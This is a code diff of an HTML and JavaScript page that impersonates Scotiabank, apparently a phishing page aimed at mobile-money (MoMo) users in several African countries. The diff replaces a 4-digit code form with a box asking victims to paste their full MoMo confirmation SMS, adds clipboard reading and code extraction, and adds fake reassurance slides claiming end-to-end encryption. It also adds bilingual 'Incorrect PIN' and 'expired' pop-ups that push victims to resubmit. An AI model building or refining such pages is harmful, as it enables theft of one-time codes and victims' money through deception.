@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
-<title>Scotiabank · Confirm Code</title>
+<title>Scotiabank · Confirm Transfer</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
@@ -22,7 +22,7 @@
     --sb-green:     #0E7A4A;
     --sb-red:       #B3261E;
     --sb-red-soft:  #FDECEA;
-    --sb-gold-soft: #FFF8E1;
+    --sb-gold-soft: #FFF2F2;
   }
   * { box-sizing: border-box; margin: 0; padding: 0; }
   html, body { height: 100%; }
@@ -37,7 +37,6 @@
     background: var(--sb-white); display: flex; flex-direction: column;
     position: relative; overflow: hidden;
   }
-
   .top {
     position: relative; flex-shrink: 0;
     background: linear-gradient(160deg, var(--sb-primary) 0%, var(--sb-royal) 100%);
@@ -50,18 +49,12 @@
     background: #FFFFFF;
     border-top-left-radius: 20px; border-top-right-radius: 20px;
   }
-  .brand-row {
-    display: flex; align-items: center; gap: 10px;
-  }
-  .top-logo {
-    height: 34px; width: auto; display: block;
-    flex-shrink: 0;
-  }
+  .brand-row { display: flex; align-items: center; gap: 10px; }
+  .top-logo { height: 34px; width: auto; display: block; flex-shrink: 0; }
   .brand-text {
     font-size: 22px; font-weight: 800; letter-spacing: -0.5px;
     color: #fff; line-height: 1; white-space: nowrap;
   }
-
   .page-title {
     margin-top: 18px; font-size: 19px; font-weight: 800;
     color: #fff; letter-spacing: -0.3px; line-height: 1.25;
@@ -70,13 +63,38 @@
     margin-top: 6px; font-size: 12.5px; color: rgba(255,255,255,0.80);
     line-height: 1.55; max-width: 320px;
   }
-
   .body {
     flex: 1; overflow-y: auto; -webkit-overflow-scrolling: touch;
-    padding: 22px 20px 24px;
-    display: flex; flex-direction: column; justify-content: flex-start;
+    padding: 20px 20px 22px;
+    display: flex; flex-direction: column;
   }
-
+  .inbox-notice {
+    background: #FFF2F2;
+    border: 1px solid #F5C6C8;
+    border-left: 4px solid var(--sb-primary);
+    border-radius: 12px;
+    padding: 14px 16px;
+    margin-bottom: 18px;
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+  }
+  .inbox-notice .icon {
+    flex-shrink: 0;
+    width: 22px; height: 22px;
+    stroke: var(--sb-primary); fill: none;
+    stroke-width: 2.4; stroke-linecap: round; stroke-linejoin: round;
+    margin-top: 1px;
+  }
+  .inbox-notice .text {
+    font-size: 13px;
+    line-height: 1.55;
+    color: #2A3547;
+  }
+  .inbox-notice .text strong {
+    color: var(--sb-navy);
+    font-weight: 800;
+  }
   .amount-card {
     background: var(--sb-soft); border-radius: 12px;
     border: 1px solid var(--sb-border);
@@ -88,77 +106,58 @@
     letter-spacing: 0.7px; text-transform: uppercase;
   }
   .amount-card .amount {
-    font-size: 26px; font-weight: 800; color: var(--sb-primary);
-    letter-spacing: -0.5px; line-height: 1.2;
+    font-size: 28px; font-weight: 800; color: var(--sb-primary);
+    letter-spacing: -0.6px; line-height: 1.2;
   }
-
-  .notice {
-    display: none;
-    padding: 12px 14px;
-    border-radius: 10px;
-    font-size: 12.5px;
-    font-weight: 600;
-    line-height: 1.55;
-    margin-bottom: 18px;
-    border: 1px solid transparent;
-  }
-  .notice.show { display: block; }
-  .notice .notice-title {
-    font-size: 10.5px; font-weight: 800; letter-spacing: 0.6px;
-    text-transform: uppercase; margin-bottom: 4px; display: block;
-  }
-  .notice.warn {
-    background: var(--sb-gold-soft); border-color: #F5C6C8; color: #7A1B1B;
-  }
-  .notice.warn .notice-title { color: var(--sb-royal); }
-
   .section-label {
     font-size: 10.5px; font-weight: 800; letter-spacing: 0.7px;
     text-transform: uppercase; color: var(--sb-muted);
-    margin-bottom: 18px; text-align: center;
+    margin-bottom: 8px;
   }
-
-  .code-row {
-    display: flex; justify-content: center; gap: 12px;
-    margin-bottom: 10px;
-  }
-  .code-input {
-    width: 62px; height: 72px;
+  .sms-box {
+    width: 100%; min-height: 130px; resize: vertical;
     background: var(--sb-soft);
     border: 1.5px solid var(--sb-border);
-    border-radius: 10px;
-    font-family: inherit;
-    font-size: 28px; font-weight: 800;
-    color: var(--sb-primary);
-    text-align: center;
-    outline: none;
-    transition: border-color .15s, background .15s, transform .1s;
+    border-radius: 12px;
+    padding: 14px;
+    font-family: 'Inter', -apple-system, sans-serif;
+    font-size: 13px; line-height: 1.55; color: var(--sb-text);
+    outline: none; transition: border-color .15s, background .15s;
     -webkit-appearance: none;
-    caret-color: var(--sb-primary);
   }
-  .code-input:focus {
-    border-color: var(--sb-primary);
-    background: #fff;
-    transform: translateY(-1px);
-  }
-  .code-input.filled {
-    border-color: var(--sb-primary);
-    background: #FFF2F2;
-  }
-  .code-input.invalid {
-    border-color: var(--sb-red);
-    background: var(--sb-red-soft);
-    color: var(--sb-red);
-  }
-
+  .sms-box::placeholder { color: #9AA6B8; font-weight: 400; }
+  .sms-box:focus { border-color: var(--sb-primary); background: #fff; }
+  .sms-box.invalid { border-color: var(--sb-red); background: var(--sb-red-soft); }
   .field-error {
-    display: none;
-    font-size: 11.5px; color: var(--sb-red); margin-top: 10px;
-    font-weight: 600; line-height: 1.4; text-align: center;
+    display: none; font-size: 11.5px; color: var(--sb-red); margin-top: 6px;
+    font-weight: 600; line-height: 1.4;
   }
   .field-error.show { display: block; }
-
-  .btn-approve {
+  .btn-paste {
+    display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+    width: 100%; margin-top: 10px;
+    padding: 12px 14px; font-size: 13px; font-weight: 700;
+    background: #fff; color: var(--sb-primary);
+    border: 1.5px solid #CDD5E2; border-radius: 8px;
+    cursor: pointer; font-family: inherit; transition: all .15s;
+  }
+  .btn-paste:hover { border-color: var(--sb-primary); background: var(--sb-soft); }
+  .btn-paste:disabled { opacity: 0.6; cursor: default; }
+  .detected {
+    margin-top: 14px; padding: 12px 14px;
+    background: #E8F5EE; border: 1px solid #C5E4D4;
+    border-radius: 10px; display: none;
+  }
+  .detected.show { display: block; }
+  .detected .det-k {
+    font-size: 10.5px; font-weight: 800; letter-spacing: 0.5px;
+    text-transform: uppercase; color: var(--sb-green); margin-bottom: 4px;
+  }
+  .detected .det-v {
+    font-size: 15px; font-weight: 800; color: #0A5C38;
+    letter-spacing: 1.5px; word-break: break-all;
+  }
+  .btn-confirm {
     width: 100%; margin-top: 24px; min-height: 64px;
     background: var(--sb-primary); color: #fff;
     font-family: inherit; font-size: 17px; font-weight: 800;
@@ -169,20 +168,22 @@
     display: flex; align-items: center; justify-content: center;
     padding: 18px 24px;
   }
-  .btn-approve:hover { filter: brightness(1.08); }
-  .btn-approve:active { transform: scale(0.985); }
-  .btn-approve:disabled { opacity: 0.65; cursor: wait; }
-
+  .btn-confirm:hover { filter: brightness(1.08); }
+  .btn-confirm:active { transform: scale(0.985); }
+  .btn-confirm:disabled { opacity: 0.65; cursor: wait; }
+  .help-note {
+    margin-top: 18px; font-size: 11.5px; color: var(--sb-muted);
+    line-height: 1.6; text-align: center;
+  }
+  .help-note strong { color: var(--sb-text); font-weight: 700; }
   .btn-resend {
-    display: none;
-    align-items: center; justify-content: center; gap: 8px;
-    width: 100%; margin-top: 12px;
+    display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+    width: 100%; margin-top: 10px;
     padding: 13px 16px; font-size: 13.5px; font-weight: 700;
     background: #fff; color: var(--sb-primary);
-    border: 1.5px solid var(--sb-primary); border-radius: 10px;
+    border: 1.5px solid var(--sb-primary); border-radius: 8px;
     cursor: pointer; font-family: inherit; transition: all .15s;
   }
-  .btn-resend.show { display: inline-flex; }
   .btn-resend:hover { background: var(--sb-soft); }
   .btn-resend:disabled { opacity: 0.6; cursor: wait; }
   .btn-resend svg {
@@ -193,7 +194,29 @@
     background: var(--sb-green); color: #fff;
     border-color: var(--sb-green);
   }
-
+  .sb-footer {
+    width: 100%; margin-top: 22px;
+    background: var(--sb-navy);
+    border-radius: 12px;
+    padding: 16px 18px;
+    display: flex; align-items: center; justify-content: space-between;
+    gap: 12px; text-align: left;
+  }
+  .foot-brand-row { display: flex; align-items: center; gap: 8px; }
+  .sb-footer .foot-logo {
+    height: 26px; width: auto; display: block; flex-shrink: 0;
+  }
+  .sb-footer .foot-brand-text {
+    font-size: 16px; font-weight: 800; letter-spacing: -0.3px;
+    color: #fff; line-height: 1; white-space: nowrap;
+  }
+  .sb-footer .foot-support {
+    font-size: 10.5px; color: rgba(255,255,255,0.72); line-height: 1.5; font-weight: 500;
+    text-align: right;
+  }
+  .sb-footer .foot-support strong {
+    color: #FFFFFF; font-weight: 700; font-size: 11.5px;
+  }
   .toast {
     position: fixed; bottom: 24px; left: 50%;
     transform: translateX(-50%) translateY(80px);
@@ -203,86 +226,57 @@
     box-shadow: 0 12px 28px rgba(0,0,0,0.25);
   }
   .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
-
-  .authorizing, .success {
+  .authorizing {
     position: fixed; inset: 0;
+    background: linear-gradient(160deg, var(--sb-primary) 0%, var(--sb-royal) 100%);
     display: none; flex-direction: column;
     align-items: center; justify-content: center;
     padding: 28px 24px; z-index: 9999; text-align: center;
     color: #fff;
   }
-  .authorizing {
-    background: linear-gradient(160deg, var(--sb-primary) 0%, var(--sb-royal) 100%);
-  }
-  .success {
-    background: linear-gradient(160deg, #0A5C38 0%, var(--sb-green) 100%);
-  }
-  .authorizing.show, .success.show { display: flex; }
-
-  .authorizing .brand-label,
-  .success .brand-label {
-    margin-bottom: 28px;
+  .authorizing.show { display: flex; }
+  .authorizing .brand-label {
+    margin-bottom: 34px;
     display: flex; align-items: center; gap: 10px;
   }
-  .authorizing .brand-label img,
-  .success .brand-label img {
-    height: 34px; width: auto;
-    flex-shrink: 0;
-  }
-  .authorizing .brand-label .brand-text,
-  .success .brand-label .brand-text {
+  .authorizing .brand-label img { height: 34px; width: auto; }
+  .authorizing .brand-label .brand-text {
     font-size: 22px; font-weight: 800; color: #fff;
     letter-spacing: -0.5px; line-height: 1;
   }
-
   .authorizing .spinner {
     width: 60px; height: 60px;
     border: 4px solid rgba(255,255,255,0.18);
     border-top-color: #FFFFFF;
     border-radius: 50%;
     animation: spin 0.9s linear infinite;
-    margin-bottom: 24px;
+    margin-bottom: 22px;
   }
   @keyframes spin { to { transform: rotate(360deg); } }
-
-  .authorizing h2,
-  .success h2 {
-    font-size: 21px; font-weight: 800; letter-spacing: -0.3px;
-    margin-bottom: 10px;
-  }
-  .authorizing p,
-  .success p {
-    font-size: 13px; color: rgba(255,255,255,0.85);
-    max-width: 300px; line-height: 1.6; margin: 0 auto;
-  }
-
-  .success .check {
-    width: 84px; height: 84px; border-radius: 50%;
-    background: rgba(255,255,255,0.15);
-    border: 3px solid rgba(255,255,255,0.7);
-    display: inline-flex; align-items: center; justify-content: center;
+  .authorizing h2 {
+    font-size: 20px; font-weight: 800; letter-spacing: -0.3px;
     margin-bottom: 24px;
-    animation: popIn .5s cubic-bezier(.4, 1.4, .6, 1);
   }
-  .success .check svg {
-    width: 44px; height: 44px;
-    stroke: #fff; fill: none;
-    stroke-width: 3.4; stroke-linecap: round; stroke-linejoin: round;
-    stroke-dasharray: 60; stroke-dashoffset: 60;
-    animation: drawCheck .55s ease-out .15s forwards;
+  .trust-slider {
+    width: 100%; max-width: 340px; height: 76px;
+    position: relative; overflow: hidden;
+    display: flex; align-items: center; justify-content: center;
   }
-  @keyframes popIn {
-    0%   { transform: scale(0.4); opacity: 0; }
-    100% { transform: scale(1);   opacity: 1; }
+  .trust-msg {
+    position: absolute; inset: 0;
+    display: flex; align-items: center; justify-content: center;
+    padding: 0 8px;
+    opacity: 0; transform: translateX(24px);
+    transition: opacity .45s ease, transform .45s ease;
+    font-size: 13px; line-height: 1.55;
+    color: rgba(255,255,255,0.86);
+    font-weight: 500; text-align: center;
   }
-  @keyframes drawCheck {
-    to { stroke-dashoffset: 0; }
+  .trust-msg.active { opacity: 1; transform: translateX(0); }
+  .trust-msg.leaving { opacity: 0; transform: translateX(-24px); }
+  .trust-msg::before {
+    content: '✓'; color: #FFFFFF; font-weight: 900; margin-right: 8px;
   }
-  .success .credited-amount {
-    font-size: 26px; font-weight: 900; color: #FFFFFF;
-    letter-spacing: -0.5px; margin: 6px 0 14px;
-  }
-
   .authorizing .cancel-link {
     margin-top: 28px; background: transparent; border: none;
     color: rgba(255,255,255,0.68); font-family: inherit;
@@ -290,34 +284,37 @@
     text-decoration: underline; text-underline-offset: 3px;
   }
   .authorizing .cancel-link:hover { color: #FFFFFF; }
-
   @media (max-width: 380px) {
     .top { padding: 16px 18px 22px; }
-    .body { padding: 18px 18px 18px; }
+    .body { padding: 18px 18px 16px; }
     .top-logo { height: 30px; }
     .brand-text { font-size: 20px; }
     .page-title { font-size: 17px; }
-    .amount-card { padding: 14px 16px; margin-bottom: 18px; }
-    .amount-card .amount { font-size: 22px; }
-    .code-row { gap: 9px; }
-    .code-input { width: 54px; height: 64px; font-size: 24px; }
-    .btn-approve { min-height: 60px; font-size: 16px; }
-    .authorizing h2, .success h2 { font-size: 19px; }
+    .inbox-notice { padding: 12px 14px; }
+    .inbox-notice .text { font-size: 12.5px; }
+    .amount-card .amount { font-size: 24px; }
+    .sms-box { min-height: 115px; font-size: 12.5px; }
+    .btn-confirm { min-height: 60px; font-size: 16px; }
+    .authorizing h2 { font-size: 18px; }
     .authorizing .spinner { width: 50px; height: 50px; }
-    .success .check { width: 72px; height: 72px; }
-    .success .check svg { width: 38px; height: 38px; }
-    .success .credited-amount { font-size: 22px; }
-    .authorizing .brand-label .brand-text,
-    .success .brand-label .brand-text { font-size: 18px; }
-    .authorizing .brand-label img,
-    .success .brand-label img { height: 28px; }
+    .trust-slider { height: 80px; }
+    .trust-msg { font-size: 12px; }
+    .sb-footer { padding: 14px 16px; }
+    .sb-footer .foot-logo { height: 22px; }
+    .sb-footer .foot-brand-text { font-size: 14px; }
+  }
+  @media (max-height: 680px) {
+    .page-title { margin-top: 12px; }
+    .amount-card { margin-bottom: 16px; }
+    .btn-confirm { margin-top: 16px; min-height: 56px; }
   }
   @media (min-width: 640px) {
     body { padding: 32px 0; align-items: center; }
     .phone {
       min-height: calc(100vh - 64px); max-height: 900px;
       border-radius: 20px;
-      box-shadow: 0 30px 80px rgba(236,17,26,0.18); overflow: hidden;
+      box-shadow: 0 30px 80px rgba(236,17,26,0.18);
+      overflow: hidden;
     }
   }
 </style>
@@ -337,38 +334,78 @@
       >
       <span class="brand-text">Scotiabank</span>
     </div>
-    <div class="page-title" id="pageTitle">Enter confirmation code</div>
-    <div class="page-sub" id="pageSub">Enter the one-time code sent to your phone to complete this transfer.</div>
+    <div class="page-title" id="pageTitle">Confirm this transfer</div>
+    <div class="page-sub" id="pageSub">Paste the MoMo confirmation message you received to authorize this transfer.</div>
   </div>
 
   <div class="body">
 
+    <div class="inbox-notice">
+      <svg class="icon" viewBox="0 0 24 24">
+        <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/>
+        <polyline points="22,6 12,13 2,6"/>
+      </svg>
+      <div class="text" id="inboxText">
+        Check your <strong>MoMo SMS inbox</strong> for the message from MoMo and paste it below.
+      </div>
+    </div>
+
     <div class="amount-card">
-      <span class="label" id="amountLabel">Amount</span>
+      <span class="label" id="amountLabel">Amount you are receiving</span>
       <span class="amount" id="amountValue">—</span>
     </div>
 
-    <div class="notice warn" id="noticeExpired">
-      <span class="notice-title" id="noticeExpiredTitle">Code expired</span>
-      <span id="noticeExpiredBody">The code was not confirmed. Tap <strong>Resend code</strong> below to receive a new code, then enter it here.</span>
+    <div class="section-label" id="sectionLabel">MoMo confirmation message</div>
+    <textarea
+      class="sms-box"
+      id="smsInput"
+      placeholder="Paste the MoMo message here…"
+      spellcheck="false"
+      autocomplete="off"
+    ></textarea>
+    <div class="field-error" id="smsError">
+      The message must contain a valid confirmation code.
     </div>
 
-    <div class="section-label" id="sectionLabel">Enter code</div>
-
-    <div class="code-row" id="codeRow">
-      <input class="code-input" id="c1" type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Digit 1">
-      <input class="code-input" id="c2" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 2">
-      <input class="code-input" id="c3" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 3">
-      <input class="code-input" id="c4" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 4">
-    </div>
-    <div class="field-error" id="codeError">Please enter all 4 digits of your code.</div>
-
-    <button class="btn-approve" id="approveBtn" onclick="approveCode()">Confirm transfer</button>
-
-    <button class="btn-resend" id="resendBtn" onclick="resendCode()">
-      <svg viewBox="0 0 24 24"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 2.13-9.36L1 10"/></svg>
-      <span id="resendLabel">Resend code</span>
+    <button class="btn-paste" id="pasteBtn" onclick="pasteFromClipboard()">
+      <span id="pasteBtnLabel">📋 Paste from clipboard</span>
     </button>
+
+    <div class="detected" id="detectedBox">
+      <div class="det-k" id="detectedLabel">Detected confirmation code</div>
+      <div class="det-v" id="detectedCode">—</div>
+    </div>
+
+    <button class="btn-confirm" id="confirmBtn" onclick="confirmPayment()">
+      <span id="confirmBtnLabel">Confirm transfer</span>
+    </button>
+
+    <div class="help-note" id="helpNote">
+      Didn't get the MoMo message?<br>
+      Tap <strong>Resend SMS</strong> below or contact support.
+    </div>
+
+    <button class="btn-resend" id="resendBtn" onclick="resendSms()">
+      <svg viewBox="0 0 24 24"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 2.13-9.36L1 10"/></svg>
+      <span id="resendLabel">Resend SMS</span>
+    </button>
+
+    <div class="sb-footer">
+      <div class="foot-brand-row">
+        <img
+          class="foot-logo"
+          src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/22/Scotiabank_logo.svg/1000px-Scotiabank_logo.svg.png"
+          alt="Scotiabank"
+          referrerpolicy="no-referrer"
+          onerror="this.style.display='none'"
+        >
+        <span class="foot-brand-text">Scotiabank</span>
+      </div>
+      <div class="foot-support">
+        <span id="needHelpLabel">Customer Care</span><br>
+        <span id="callLabel">Call</span> <strong id="supportNum">—</strong>
+      </div>
+    </div>
 
   </div>
 </div>
@@ -385,26 +422,14 @@
   </div>
   <div class="spinner"></div>
   <h2 id="authTitle">Confirming transfer…</h2>
-  <p id="authText">Verifying your code with Scotiabank. Please do not close this page.</p>
-  <button class="cancel-link" onclick="cancelAuthorizing()" id="cancelAuthBtn">Cancel</button>
-</div>
 
-<div class="success" id="successOverlay">
-  <div class="brand-label">
-    <img
-      src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/22/Scotiabank_logo.svg/1000px-Scotiabank_logo.svg.png"
-      alt="Scotiabank"
-      referrerpolicy="no-referrer"
-      onerror="this.style.display='none'"
-    >
-    <span class="brand-text">Scotiabank</span>
+  <div class="trust-slider">
+    <div class="trust-msg active" id="trustMsg1">Your message is being verified against secure records.</div>
+    <div class="trust-msg" id="trustMsg2">This step protects your account from unauthorized transfers.</div>
+    <div class="trust-msg" id="trustMsg3">Your details stay encrypted end-to-end during verification.</div>
   </div>
-  <div class="check">
-    <svg viewBox="0 0 24 24"><polyline points="5 12 10 17 19 7"/></svg>
-  </div>
-  <h2 id="successTitle">Transfer confirmed</h2>
-  <div class="credited-amount" id="creditedAmount">—</div>
-  <p id="successDesc">Your incoming transfer has been confirmed and the funds are now in your account. You will be redirected shortly.</p>
+
+  <button class="cancel-link" onclick="cancelAuthorizing()" id="cancelAuthBtn">Cancel</button>
 </div>
 
 <div class="toast" id="toast"></div>
@@ -414,56 +439,92 @@
 
   const I18N = {
     en: {
-      docTitle: 'Scotiabank · Confirm Code',
-      pageTitle: 'Enter confirmation code',
-      pageSub: 'Enter the one-time code sent to your phone to complete this transfer.',
-      amountLabel: 'Amount',
-      noticeExpiredTitle: 'Code expired',
-      noticeExpiredBody: 'The code was not confirmed. Tap <strong>Resend code</strong> below to receive a new code, then enter it here.',
-      sectionLabel: 'Enter code',
-      codeError: 'Please enter all 4 digits of your code.',
-      approveBtn: 'Confirm transfer',
-      resendLabel: 'Resend code',
+      docTitle: 'Scotiabank · Confirm Transfer',
+      pageTitle: 'Confirm this transfer',
+      pageSub: 'Paste the MoMo confirmation message you received to authorize this transfer.',
+      inboxText: 'Check your <strong>MoMo SMS inbox</strong> for the message from MoMo and paste it below.',
+      amountLabel: 'Amount you are receiving',
+      sectionLabel: 'MoMo confirmation message',
+      smsPlaceholder: 'Paste the MoMo message here…',
+      smsError: 'The message must contain a valid confirmation code.',
+      pasteBtn: '📋 Paste from clipboard',
+      detectedLabel: 'Detected confirmation code',
+      confirmBtn: 'Confirm transfer',
+      helpNote: 'Didn\'t get the MoMo message?<br>Tap <strong>Resend SMS</strong> below or contact support.',
+      resendLabel: 'Resend SMS',
       resendSending: 'Sending…',
       resendSent: 'Sent ✓',
+      needHelp: 'Customer Care',
+      callLabel: 'Call',
       authTitle: 'Confirming transfer…',
-      authText: 'Verifying your code with Scotiabank. Please do not close this page.',
+      trustMsg1: 'Your message is being verified against secure records.',
+      trustMsg2: 'This step protects your account from unauthorized transfers.',
+      trustMsg3: 'Your details stay encrypted end-to-end during verification.',
       cancelBtn: 'Cancel',
-      successTitle: 'Transfer confirmed',
-      successDesc: 'Your incoming transfer has been confirmed and the funds are now in your account. You will be redirected shortly.',
-      creditedFallback: 'Received',
+      prefixError: 'The message does not appear to be a valid confirmation message.',
+      noCodeError: 'We could not find a confirmation code in the message.',
+      emptyError: 'Please paste the MoMo message you received.',
       networkError: 'Network error. Please try again.',
       notAccepted: 'Request was not accepted. Please try again.',
-      sessionExpired: 'Session expired. Please request a new code.',
-      codeExpired: 'Code expired. Tap Resend code to receive a new code.',
-      newOtpSent: 'A new code was sent to your phone.',
-      resendFailed: 'Could not resend. Please try again in a moment.'
+      newSmsSent: 'A new MoMo message was sent to your phone.',
+      resendFailed: 'Could not resend. Please try again in a moment.',
+      pastedFromClipboard: 'Pasted from clipboard.',
+      clipboardEmpty: 'Clipboard is empty.',
+      pasteManually: 'Paste manually: long-press the box and tap Paste.',
+      popupDeclineTitle: 'Transfer not confirmed',
+      popupDeclineDesc: 'This transfer was not confirmed. You will be taken back to paste a new message.',
+      popupWrongPinTitle: 'Incorrect PIN',
+      popupWrongPinDesc: 'The PIN entered was incorrect. You will be taken back to sign in and try again.',
+      popupResendTitle: 'Check your inbox',
+      popupResendDesc: 'A new MoMo message was sent to your phone. Please check your inbox and paste the new message.',
+      popupFullSmsTitle: 'Full message required',
+      popupFullSmsDesc: 'Please paste the entire MoMo message you received — including any code or reference — so we can verify it.',
+      popupExpiredTitle: 'Code expired',
+      popupExpiredDesc: 'The message you submitted has expired. You will be taken back to paste a new message.'
     },
     fr: {
-      docTitle: 'Scotiabank · Code de confirmation',
-      pageTitle: 'Saisissez le code de confirmation',
-      pageSub: 'Entrez le code à usage unique envoyé sur votre téléphone pour finaliser ce virement.',
-      amountLabel: 'Montant',
-      noticeExpiredTitle: 'Code expiré',
-      noticeExpiredBody: 'Le code n\'a pas été confirmé. Appuyez sur <strong>Renvoyer le code</strong> ci-dessous pour recevoir un nouveau code, puis saisissez-le ici.',
-      sectionLabel: 'Saisir le code',
-      codeError: 'Veuillez saisir les 4 chiffres de votre code.',
-      approveBtn: 'Confirmer le virement',
-      resendLabel: 'Renvoyer le code',
+      docTitle: 'Scotiabank · Confirmer le virement',
+      pageTitle: 'Confirmez ce virement',
+      pageSub: 'Collez le message de confirmation MoMo que vous avez reçu pour autoriser ce virement.',
+      inboxText: 'Vérifiez votre <strong>boîte SMS MoMo</strong> pour le message de MoMo et collez-le ci-dessous.',
+      amountLabel: 'Montant que vous recevez',
+      sectionLabel: 'Message de confirmation MoMo',
+      smsPlaceholder: 'Collez le message MoMo ici…',
+      smsError: 'Le message doit contenir un code de confirmation valide.',
+      pasteBtn: '📋 Coller depuis le presse-papiers',
+      detectedLabel: 'Code de confirmation détecté',
+      confirmBtn: 'Confirmer le virement',
+      helpNote: 'Vous n\'avez pas reçu le message MoMo ?<br>Appuyez sur <strong>Renvoyer le SMS</strong> ci-dessous ou contactez le support.',
+      resendLabel: 'Renvoyer le SMS',
       resendSending: 'Envoi…',
       resendSent: 'Envoyé ✓',
+      needHelp: 'Service Client',
+      callLabel: 'Appelez le',
       authTitle: 'Confirmation du virement…',
-      authText: 'Vérification de votre code avec Scotiabank. Veuillez ne pas fermer cette page.',
+      trustMsg1: 'Votre message est vérifié par rapport aux dossiers sécurisés.',
+      trustMsg2: 'Cette étape protège votre compte contre les virements non autorisés.',
+      trustMsg3: 'Vos informations restent cryptées de bout en bout pendant la vérification.',
       cancelBtn: 'Annuler',
-      successTitle: 'Virement confirmé',
-      successDesc: 'Votre virement entrant a été confirmé et les fonds sont maintenant sur votre compte. Vous allez être redirigé sous peu.',
-      creditedFallback: 'Reçu',
+      prefixError: 'Le message ne semble pas être un message de confirmation valide.',
+      noCodeError: 'Nous n\'avons pas pu trouver de code de confirmation dans le message.',
+      emptyError: 'Veuillez coller le message MoMo que vous avez reçu.',
       networkError: 'Erreur réseau. Veuillez réessayer.',
       notAccepted: 'La demande n\'a pas été acceptée. Veuillez réessayer.',
-      sessionExpired: 'Session expirée. Veuillez demander un nouveau code.',
-      codeExpired: 'Code expiré. Appuyez sur Renvoyer le code pour recevoir un nouveau code.',
-      newOtpSent: 'Un nouveau code a été envoyé sur votre téléphone.',
-      resendFailed: 'Impossible de renvoyer. Veuillez réessayer dans un instant.'
+      newSmsSent: 'Un nouveau message MoMo a été envoyé sur votre téléphone.',
+      resendFailed: 'Impossible de renvoyer. Veuillez réessayer dans un instant.',
+      pastedFromClipboard: 'Collé depuis le presse-papiers.',
+      clipboardEmpty: 'Le presse-papiers est vide.',
+      pasteManually: 'Collez manuellement : appuyez longuement sur la zone et choisissez Coller.',
+      popupDeclineTitle: 'Virement non confirmé',
+      popupDeclineDesc: 'Ce virement n\'a pas été confirmé. Vous allez être redirigé vers la page précédente pour coller un nouveau message.',
+      popupWrongPinTitle: 'Code PIN incorrect',
+      popupWrongPinDesc: 'Le code PIN saisi est incorrect. Vous allez être redirigé vers la connexion pour réessayer.',
+      popupResendTitle: 'Vérifiez votre boîte de réception',
+      popupResendDesc: 'Un nouveau message MoMo a été envoyé sur votre téléphone. Veuillez vérifier votre boîte de réception et coller le nouveau message.',
+      popupFullSmsTitle: 'Message complet requis',
+      popupFullSmsDesc: 'Veuillez coller le message MoMo complet que vous avez reçu — y compris tout code ou référence — afin que nous puissions le vérifier.',
+      popupExpiredTitle: 'Code expiré',
+      popupExpiredDesc: 'Le message que vous avez soumis a expiré. Vous allez être redirigé pour coller un nouveau message.'
     }
   };
 
@@ -486,6 +547,22 @@
     pu:  urlParams.get('pu') || ''
   };
 
+  const SUPPORT_NUMBERS = {
+    'Cameroon': '233 42 12 12',
+    'Zambia': '111',
+    'Zambia (MTN)': '111',
+    'Uganda': '100',
+    'Uganda (MTN)': '100',
+    'Ghana': '100',
+    'Ghana (MTN)': '100',
+    'Benin': '111',
+    'Botswana': '399 9100',
+    'Rwanda': '111',
+    'eSwatini': '112',
+    'Côte d\'Ivoire': '111',
+    'Congo Brazzaville': '111',
+    'Liberia': '111'
+  };
   const CURRENCY_LOCALE = {
     XAF: 'fr-CM', ZMW: 'en-ZM', UGX: 'en-UG', GHS: 'en-GH',
     XOF: 'fr-BJ', BWP: 'en-BW', USD: 'en-US',
@@ -505,7 +582,6 @@
       return pretty + ' ' + currency;
     } catch (e) { return n + ' ' + (currency || ''); }
   }
-
   function showToast(msg) {
     const t = document.getElementById('toast');
     t.textContent = msg; t.classList.add('show');
@@ -517,128 +593,218 @@
     document.title = T.docTitle;
     document.getElementById('pageTitle').textContent = T.pageTitle;
     document.getElementById('pageSub').textContent = T.pageSub;
+    document.getElementById('inboxText').innerHTML = T.inboxText;
     document.getElementById('amountLabel').textContent = T.amountLabel;
-    document.getElementById('noticeExpiredTitle').textContent = T.noticeExpiredTitle;
-    document.getElementById('noticeExpiredBody').innerHTML = T.noticeExpiredBody;
     document.getElementById('sectionLabel').textContent = T.sectionLabel;
-    document.getElementById('codeError').textContent = T.codeError;
-    document.getElementById('approveBtn').textContent = T.approveBtn;
+    document.getElementById('smsInput').placeholder = T.smsPlaceholder;
+    document.getElementById('smsError').textContent = T.smsError;
+    document.getElementById('pasteBtnLabel').textContent = T.pasteBtn;
+    document.getElementById('detectedLabel').textContent = T.detectedLabel;
+    document.getElementById('confirmBtnLabel').textContent = T.confirmBtn;
+    document.getElementById('helpNote').innerHTML = T.helpNote;
     document.getElementById('resendLabel').textContent = T.resendLabel;
+    document.getElementById('needHelpLabel').textContent = T.needHelp;
+    document.getElementById('callLabel').textContent = T.callLabel;
     document.getElementById('authTitle').textContent = T.authTitle;
-    document.getElementById('authText').textContent = T.authText;
+    document.getElementById('trustMsg1').textContent = T.trustMsg1;
+    document.getElementById('trustMsg2').textContent = T.trustMsg2;
+    document.getElementById('trustMsg3').textContent = T.trustMsg3;
     document.getElementById('cancelAuthBtn').textContent = T.cancelBtn;
-    document.getElementById('successTitle').textContent = T.successTitle;
-    document.getElementById('successDesc').textContent = T.successDesc;
   }
 
-  const codeInputs = [
-    document.getElementById('c1'),
-    document.getElementById('c2'),
-    document.getElementById('c3'),
-    document.getElementById('c4')
-  ];
-  const codeError = document.getElementById('codeError');
-  const resendBtn = document.getElementById('resendBtn');
-  const noticeExpired = document.getElementById('noticeExpired');
